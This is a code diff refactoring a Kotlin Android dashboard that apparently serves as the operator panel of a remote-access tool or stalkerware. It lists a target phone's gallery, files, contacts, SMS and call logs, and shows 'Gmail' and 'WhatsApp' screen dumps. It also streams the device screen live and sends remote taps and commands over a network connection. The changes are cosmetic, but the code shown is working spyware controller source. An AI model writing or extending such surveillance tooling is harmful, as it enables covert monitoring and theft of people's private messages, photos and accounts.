@@ -40,7 +40,6 @@ import com.fixo.control.net.Net
 import com.fixo.control.ui.*
 import org.json.JSONArray
 import org.json.JSONObject
-import java.io.File
 
 data class DeviceInfo(val model: String, val android: String, val online: Boolean)
 data class GalleryItem(val name: String, val b64: String)
@@ -64,7 +63,6 @@ fun DashboardScreen(
     var tapX by remember { mutableStateOf("540") }
     var tapY by remember { mutableStateOf("1200") }
 
-    // data states
     var gallery by remember { mutableStateOf<List<GalleryItem>>(emptyList()) }
     var files by remember { mutableStateOf<List<FileItem>>(emptyList()) }
     var currentPath by remember { mutableStateOf("/sdcard") }
@@ -74,7 +72,7 @@ fun DashboardScreen(
     var gmailDump by remember { mutableStateOf("") }
     var waDump by remember { mutableStateOf("") }
 
-    var activeScreen by remember { mutableStateOf("dash") }   // dash, gallery, files, contacts, sms, calls, gmail, wa
+    var activeScreen by remember { mutableStateOf("dash") }
     var viewImage by remember { mutableStateOf<GalleryItem?>(null) }
     var viewFile by remember { mutableStateOf<FileItem?>(null) }
 
@@ -159,11 +157,8 @@ fun DashboardScreen(
     LaunchedEffect(key) { net.connect() }
     DisposableEffect(Unit) { onDispose { net.disconnect() } }
 
-    // sub-screens
     when (activeScreen) {
-        "gallery" -> GalleryScreen(gallery, onBack = { activeScreen = "dash" }) { item ->
-            viewImage = item
-        }
+        "gallery" -> GalleryScreen(gallery, onBack = { activeScreen = "dash" }) { item -> viewImage = item }
         "files" -> FilesScreen(
             files, currentPath,
             onBack = { activeScreen = "dash" },
@@ -179,36 +174,27 @@ fun DashboardScreen(
         "calls" -> CallsScreen(calls, onBack = { activeScreen = "dash" })
         "gmail" -> DumpScreen("Gmail Screen Dump", gmailDump, onBack = { activeScreen = "dash" })
         "wa" -> DumpScreen("WhatsApp Screen Dump", waDump, onBack = { activeScreen = "dash" })
-        else -> {
-            // main dashboard
-            DashboardMain(
-                key, online, wsStatus, device, screenB64, screenOn, tapX, tapY,
-                onTapX = { tapX = it }, onTapY = { tapY = it },
-                onCmd = { type, extra ->
-                    net.send(JSONObject().apply {
-                        put("type", type)
-                        extra?.let { for (k in it.keys()) put(k, it[k]) }
-                    })
-                },
-                onScreenToggle = {
-                    screenOn = !screenOn
-                    net.send(JSONObject().put("type", if (screenOn) "screen_start" else "screen_stop"))
-                    if (!screenOn) screenB64 = null
-                },
-                onTap = {
-                    net.send(JSONObject().apply {
-                        put("type", "tap")
-                        put("x", tapX.toIntOrNull() ?: 0)
-                        put("y", tapY.toIntOrNull() ?: 0)
-                    })
-                },
-                onOwner = onOwner,
-                onLogout = onLogout
-            )
-        }
+        else -> DashboardMain(
+            key, online, wsStatus, device, screenB64, screenOn, tapX, tapY,
+            onTapX = { tapX = it }, onTapY = { tapY = it },
+            onSend = { json -> net.send(json) },
+            onScreenToggle = {
+                screenOn = !screenOn
+                net.send(JSONObject().put("type", if (screenOn) "screen_start" else "screen_stop"))
+                if (!screenOn) screenB64 = null
+            },
+            onTap = {
+                net.send(JSONObject().apply {
+                    put("type", "tap")
+                    put("x", tapX.toIntOrNull() ?: 0)
+                    put("y", tapY.toIntOrNull() ?: 0)
+                })
+            },
+            onOwner = onOwner,
+            onLogout = onLogout
+        )
     }
 
-    // full image viewer dialog
     viewImage?.let { item ->
         AlertDialog(
             onDismissRequest = { viewImage = null },
@@ -229,15 +215,13 @@ fun DashboardScreen(
                         android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size)?.asImageBitmap()
                     } catch (_: Exception) { null }
                 }
-                if (bmp != null) {
-                    Image(bmp, "img", Modifier.fillMaxWidth().heightIn(max = 400.dp), contentScale = ContentScale.Fit)
-                } else Text("failed to decode", color = Color.Red)
+                if (bmp != null) Image(bmp, "img", Modifier.fillMaxWidth().heightIn(max = 400.dp), contentScale = ContentScale.Fit)
+                else Text("failed to decode", color = Color.Red)
             },
             containerColor = Color(0xFF1A0008)
         )
     }
 
-    // file save dialog
     viewFile?.let { item ->
         AlertDialog(
             onDismissRequest = { viewFile = null },
@@ -262,7 +246,7 @@ private fun DashboardMain(
     key: String, online: Boolean, wsStatus: String, device: DeviceInfo?,
     screenB64: String?, screenOn: Boolean, tapX: String, tapY: String,
     onTapX: (String) -> Unit, onTapY: (String) -> Unit,
-    onCmd: (String, Map<String, Any>?) -> Unit,
+    onSend: (JSONObject) -> Unit,
     onScreenToggle: () -> Unit,
     onTap: () -> Unit,
     onOwner: () -> Unit, onLogout: () -> Unit
@@ -342,7 +326,9 @@ private fun DashboardMain(
             cmds.chunked(2).forEach { row ->
                 Row(Modifier.fillMaxWidth(), horizontalArrangement = Arrangement.spacedBy(8.dp)) {
                     row.forEach { (label, type) ->
-                        CmdTile(label, Modifier.weight(1f)) { onCmd(type, null) }
+                        CmdTile(label, Modifier.weight(1f)) {
+                            onSend(JSONObject().put("type", type))
+                        }
                     }
                     if (row.size == 1) Spacer(Modifier.weight(1f))
                 }
@@ -581,7 +567,6 @@ fun ScreenImage(b64: String) {
     if (bmp != null) Image(bmp, "screen", Modifier.fillMaxSize(), contentScale = ContentScale.Fit)
 }
 
-// save helpers
 private fun saveBase64(ctx: Context, name: String, b64: String) {
     try {
         val bytes = Base64.decode(b64, Base64.DEFAULT)
